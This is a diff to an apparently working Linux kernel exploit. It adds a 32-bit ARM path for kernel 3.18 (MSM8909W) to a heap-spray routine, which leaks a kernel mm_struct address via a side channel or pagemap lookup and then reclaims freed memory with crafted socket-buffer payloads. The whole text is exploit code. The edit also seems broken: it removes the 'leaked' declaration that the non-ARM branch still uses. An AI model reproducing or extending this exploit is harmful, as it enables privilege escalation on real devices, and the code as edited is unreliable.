@@ -618,6 +618,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   skb_buf = malloc(SKB_SEND_SIZE);
   memset(skb_buf, 0x41, SKB_SEND_SIZE);
 
+#if !defined(__arm__)
   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
     prepare_ctx.childs[i] = clone_child();
     prepare_ctx.memfds[i] = open_memfd(prepare_ctx.childs[i]);
@@ -719,19 +720,46 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   kernelsnitch_bruteforce(ks);
   pr_info("[spray] mm_struct leaked=0x%zx +%lldms\n",
           (size_t)ks->mm_struct, ms_since(&t_spray));
-  uintptr_t leaked = ks->mm_struct;
-  last_mm_struct = leaked;
-  if (leaked == (uintptr_t)-1) {
-    pr_warning("KernelSnitch mm_struct leak failed\n");
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
+#endif
+#if defined(__arm__)
+  /* 32-bit ARM Linux 3.18: Use pagemap or fallback physical region */
+  static void *user_payload_page = NULL;
+  if (!user_payload_page) {
+    user_payload_page = mmap(NULL, PAGE_SIZE * 8, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS | MAP_POPULATE, -1, 0);
+  }
+  uintptr_t base = 0;
+  if (user_payload_page != MAP_FAILED) {
+    memset(user_payload_page, 0, PAGE_SIZE * 8);
+    int pm_fd = open("/proc/self/pagemap", O_RDONLY);
+    if (pm_fd >= 0) {
+      uint64_t entry = 0;
+      off_t offset = ((uintptr_t)user_payload_page / PAGE_SIZE) * sizeof(uint64_t);
+      if (pread(pm_fd, &entry, sizeof(entry), offset) == sizeof(entry)) {
+        if (entry & (1ULL << 63)) { /* Page present */
+          uint64_t pfn = entry & ((1ULL << 55) - 1);
+          uint64_t phys_addr = pfn << PAGE_SHIFT;
+          /* On MSM8909W (3.18), Phys 0x80000000 -> Kernel VA 0xC0000000 (+0x40000000) */
+          base = (uintptr_t)(phys_addr + 0x40000000ULL);
+          pr_info("[spray 32bit] pagemap PFN=0x%llx Phys=0x%llx -> Kernel VA=0x%zx\n",
+                  (unsigned long long)pfn, (unsigned long long)phys_addr, base);
+        }
+      }
+      close(pm_fd);
     }
-    cleanup_page_prepare_state();
-    return 0;
   }
 
+  if (!base) {
+    /* Fallback to default kernel lowmem region if pagemap unreadable */
+    base = 0x80000000ULL + 0x40000000ULL; /* 0xC0000000 default region */
+    pr_warning("[spray 32bit] pagemap unreadable, using fallback Kernel VA 0x%zx\n", base);
+  }
+
+  last_mm_struct = base;
+  if (!prepare_skb_payload(base, payload_mode)) {
+    pr_warning("[spray 32bit] prepare_skb_payload failed\n");
+    return 0;
+  }
+#else
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
   if (!prepare_skb_payload(base, payload_mode)) {
     kernelsnitch_cleanup(ks);
@@ -742,6 +770,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     cleanup_page_prepare_state();
     return 0;
   }
+#endif
 
   SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv));
   int sndbuf = 1 << 20;
@@ -770,6 +799,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   sched_yield();
   sched_yield();
   sched_yield();
+#if !defined(__arm__)
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     SYSCHK(close(pre_ctx.memfds[i]));
     pre_ctx.memfds[i] = -1;
@@ -791,6 +821,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   sched_yield();
   SYSCHK(close(memfd_leak));
   memfd_leak = -1;
+#endif
   for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
     errno = 0;
     ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
@@ -798,15 +829,18 @@ uintptr_t prepare_kernel_page(int payload_mode) {
       break;
     }
   }
-  pr_info("[spray] payload ready +%lldms\n", ms_since(&t_spray));
-  kernelsnitch_cleanup(ks);
-  ks = NULL;
+  if (ks) {
+    kernelsnitch_cleanup(ks);
+    ks = NULL;
+  }
 
+#if !defined(__arm__)
   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
     SYSCHK(close(prepare_ctx.memfds[i]));
     prepare_ctx.memfds[i] = -1;
     kill_child(prepare_ctx.childs[i]);
   }
+#endif
 
   return base;
 }
